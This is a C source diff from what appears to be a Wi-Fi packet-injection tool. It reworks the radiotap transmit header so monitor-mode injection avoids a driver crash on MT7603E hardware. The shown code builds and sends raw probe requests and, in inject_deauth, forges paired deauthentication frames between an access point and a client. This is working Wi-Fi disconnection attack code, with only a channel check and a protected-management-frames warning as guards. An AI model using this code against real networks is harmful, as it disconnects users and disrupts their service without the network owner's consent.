@@ -7,18 +7,29 @@
 #include <sys/socket.h>
 #include <linux/if_packet.h>
 
-static const uint8_t RADIOTAP_TX_NOACK[10] = {
-    0x00, 0x00, 0x0a, 0x00,
-    0x00, 0x80, 0x00, 0x00,
-    0x08, 0x00
-};
+/*
+ * 12-byte Radiotap TX header WITH IEEE80211_RADIOTAP_RATE (bit 2) + TX_FLAGS (bit 15).
+ * CRITICAL FOR MT7603E / Linux 6.1 mac80211:
+ *   Setting RATE populates info->control.rates[0].count = 1 (fixed_rate = true),
+ *   so mt7603_fill_txs() takes `if (fixed_rate && !probe) goto out;` and NEVER
+ *   dereferences NULL/uninitialized sta->rate_set_tsf on monitor TX!
+ *   Byte 8: 0x02 = 1 Mbps (2.4GHz), 0x0c = 6 Mbps (5GHz); Byte 9: pad; Bytes 10..11: 0x0018 (NOACK|NOSEQ)
+ */
+static void build_radiotap_tx(const r3g_ctx_t *ctx, uint8_t out[12]) {
+    out[0]  = 0x00; out[1]  = 0x00; /* version, pad */
+    out[2]  = 0x0c; out[3]  = 0x00; /* it_len = 12 */
+    out[4]  = 0x04; out[5]  = 0x80; out[6] = 0x00; out[7] = 0x00; /* RATE | TX_FLAGS */
+    out[8]  = (ctx->freq_mhz >= 3000) ? 0x0c : 0x02; /* 6Mbps (5G) or 1Mbps (2.4G) */
+    out[9]  = 0x00; /* alignment pad */
+    out[10] = 0x18; out[11] = 0x00; /* IEEE80211_RADIOTAP_F_TX_NOACK | NOSEQ */
+}
 
 static int send_raw_frame(r3g_ctx_t *ctx, const uint8_t *frame, size_t len) {
     if (ctx->mon_fd < 0 || ctx->mon_ifindex <= 0) return -ENODEV;
     struct sockaddr_ll sll;
     memset(&sll, 0, sizeof(sll));
-    sll.sll_family  = AF_PACKET;
-    sll.sll_ifindex = ctx->mon_ifindex;
+    sll.sll_family   = AF_PACKET;
+    sll.sll_ifindex  = ctx->mon_ifindex;
 
     pthread_mutex_lock(&ctx->mon_tx_lock);
     ssize_t n = sendto(ctx->mon_fd, frame, len, 0, (struct sockaddr *)&sll, sizeof(sll));
@@ -67,8 +78,8 @@ int inject_probe_req(r3g_ctx_t *ctx, const uint8_t bssid[6], const char *ssid,
 
     uint8_t buf[128];
     size_t pos = 0;
-    memcpy(buf + pos, RADIOTAP_TX_NOACK, sizeof(RADIOTAP_TX_NOACK));
-    pos += sizeof(RADIOTAP_TX_NOACK);
+    build_radiotap_tx(ctx, buf + pos);
+    pos += 12;
 
     buf[pos++] = 0x40; buf[pos++] = 0x00;
     buf[pos++] = 0x00; buf[pos++] = 0x00;
@@ -170,17 +181,19 @@ int inject_deauth(r3g_ctx_t *ctx, const uint8_t bssid[6], const uint8_t sta[6],
     if (!verify_tx_channel_allowed(ctx, err_buf, err_len)) return -EPERM;
     if (pmf_warn && ap_pmf == PMF_REQUIRED) *pmf_warn = true;
 
-    uint8_t f_ap2sta[sizeof(RADIOTAP_TX_NOACK) + 26];
-    uint8_t f_sta2ap[sizeof(RADIOTAP_TX_NOACK) + 26];
-    size_t rt_len = sizeof(RADIOTAP_TX_NOACK);
+    uint8_t rt_tx[12];
+    build_radiotap_tx(ctx, rt_tx);
+    uint8_t f_ap2sta[12 + 26];
+    uint8_t f_sta2ap[12 + 26];
+    size_t rt_len = 12;
 
-    memcpy(f_ap2sta, RADIOTAP_TX_NOACK, rt_len);
+    memcpy(f_ap2sta, rt_tx, rt_len);
     uint8_t *m1 = f_ap2sta + rt_len;
     m1[0] = 0xc0; m1[1] = 0x00; m1[2] = 0x3a; m1[3] = 0x01;
     memcpy(m1 + 4, sta, 6); memcpy(m1 + 10, bssid, 6); memcpy(m1 + 16, bssid, 6);
     m1[22] = 0x00; m1[23] = 0x00; m1[24] = 0x07; m1[25] = 0x00;
 
-    memcpy(f_sta2ap, RADIOTAP_TX_NOACK, rt_len);
+    memcpy(f_sta2ap, rt_tx, rt_len);
     uint8_t *m2 = f_sta2ap + rt_len;
     m2[0] = 0xc0; m2[1] = 0x00; m2[2] = 0x3a; m2[3] = 0x01;
     memcpy(m2 + 4, bssid, 6); memcpy(m2 + 10, sta, 6); memcpy(m2 + 16, bssid, 6);
